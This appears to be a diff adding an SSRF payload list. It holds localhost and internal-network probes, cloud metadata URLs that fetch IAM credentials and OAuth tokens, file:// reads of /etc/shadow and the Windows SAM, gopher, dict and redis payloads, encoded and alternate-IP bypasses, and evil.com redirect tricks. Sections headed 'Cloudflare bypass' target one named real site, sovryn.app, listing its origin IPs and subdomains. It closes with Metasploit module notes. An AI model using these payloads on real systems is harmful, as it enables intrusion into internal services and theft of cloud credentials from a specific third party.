@@ -1,0 +1,190 @@
+SSRF (Server-Side Request Forgery) Payloads
+============================================
+
+BASIC SSRF PAYLOADS:
+--------------------
+http://127.0.0.1
+http://127.0.0.1:80
+http://127.0.0.1:443
+http://127.0.0.1:22
+http://127.0.0.1:3306
+http://127.0.0.1:5432
+http://127.0.0.1:6379
+http://127.0.0.1:27017
+http://localhost
+http://localhost:80
+http://localhost:443
+http://localhost:22
+http://localhost:3306
+http://localhost:5432
+http://localhost:6379
+http://localhost:27017
+http://0.0.0.0
+http://0.0.0.0:80
+http://[::1]
+http://[::1]:80
+http://[::1]:443
+
+CLOUDFLARE BYPASS (For sovryn.app):
+------------------------------------
+http://104.26.0.181
+http://172.67.68.94
+http://104.26.1.181
+http://sovryn.app:80
+http://sovryn.app:443
+http://sovryn.app:8080
+http://stay.sovryn.app
+http://origins.sovryn.app
+http://bos-origins.sovryn.app
+http://forum.sovryn.app
+
+INTERNAL NETWORK SCANNING:
+--------------------------
+http://192.168.1.1
+http://192.168.0.1
+http://10.0.0.1
+http://172.16.0.1
+http://192.168.1.1:80
+http://192.168.1.1:443
+http://192.168.1.1:8080
+http://192.168.1.1:8443
+http://192.168.1.1:3389
+http://192.168.1.1:5985
+http://192.168.1.1:5986
+
+CLOUD METADATA ENDPOINTS:
+-------------------------
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://169.254.169.254/latest/user-data
+http://169.254.169.254/latest/dynamic/instance-identity/document
+http://169.254.169.254/metadata/instance?api-version=2017-08-01
+http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01
+http://metadata.google.internal/computeMetadata/v1/instance/
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+http://100.100.100.200/latest/meta-data/
+http://192.0.0.192/latest/meta-data/
+
+FILE PROTOCOL:
+--------------
+file:///etc/passwd
+file:///etc/shadow
+file:///etc/hosts
+file:///windows/system32/config/sam
+file:///windows/win.ini
+file:///proc/version
+file:///proc/self/environ
+file://c:/windows/system32/config/sam
+file://c:/windows/win.ini
+
+GOPHER PROTOCOL:
+----------------
+gopher://127.0.0.1:80
+gopher://127.0.0.1:3306
+gopher://127.0.0.1:6379
+gopher://127.0.0.1:27017
+gopher://127.0.0.1:22
+
+DICT PROTOCOL:
+--------------
+dict://127.0.0.1:11211
+dict://127.0.0.1:6379
+dict://127.0.0.1:3306
+
+LDAP PROTOCOL:
+--------------
+ldap://127.0.0.1:389
+ldap://127.0.0.1:636
+ldap://localhost:389
+
+REDIS PROTOCOL:
+---------------
+redis://127.0.0.1:6379
+redis://localhost:6379
+
+ENCODED PAYLOADS:
+-----------------
+http://%31%32%37%2E%30%2E%30%2E%31
+http://%6C%6F%63%61%6C%68%6F%73%74
+http://127.0.0.1%23@origin.com
+http://127.0.0.1%3F@origin.com
+http://127.0.0.1%40origin.com
+
+DOUBLE ENCODED:
+---------------
+http://%32%35%35%2E%32%35%35%2E%32%35%35%2E%32%35%35
+http://%31%32%37%2E%30%2E%30%2E%31
+
+IPV6:
+-----
+http://[::1]
+http://[::1]:80
+http://[::1]:443
+http://[::ffff:127.0.0.1]
+http://[::ffff:127.0.0.1]:80
+
+OCTAL IP:
+---------
+http://0177.0.0.1
+http://0177.0000.0000.0001
+http://2130706433
+http://0x7f000001
+
+DECIMAL IP:
+-----------
+http://2130706433
+http://3232235521
+http://167772161
+
+HEX IP:
+-------
+http://0x7f.0x00.0x00.0x01
+http://0x7f000001
+
+MIXED FORMATS:
+--------------
+http://127.1
+http://127.0.1
+http://127.000000000.0.1
+http://127.0.0.1:80@evil.com
+http://127.0.0.1#@evil.com
+http://127.0.0.1?@evil.com
+
+REDIRECT CHAINS:
+----------------
+http://origin.com/redirect.php?url=http://127.0.0.1
+http://origin.com/redirect.php?url=http://169.254.169.254/latest/meta-data/
+
+DNS REBINDING:
+--------------
+http://origin.com (with DNS TTL=0 pointing to 127.0.0.1)
+http://127.0.0.1.origin.com (subdomain takeover)
+
+BLIND SSRF (Time-based):
+------------------------
+http://origin.com:80 (if slow, indicates connection attempt)
+http://origin.com:443
+http://origin.com:22
+http://origin.com:3306
+
+CLOUDFLARE SPECIFIC:
+--------------------
+http://104.26.0.181
+http://172.67.68.94
+http://104.26.1.181
+http://sovryn.app
+http://stay.sovryn.app
+http://origins.sovryn.app
+http://bos-origins.sovryn.app
+http://forum.sovryn.app
+
+METASPLOIT SSRF MODULES:
+------------------------
+auxiliary/server/http_ntlmrelay
+- Set SRVHOST and SRVPORT
+- Set URIPATH
+
+exploit/multi/http/generic_http_dns_tunneling
+- Set RHOSTS
+- Set payload
+
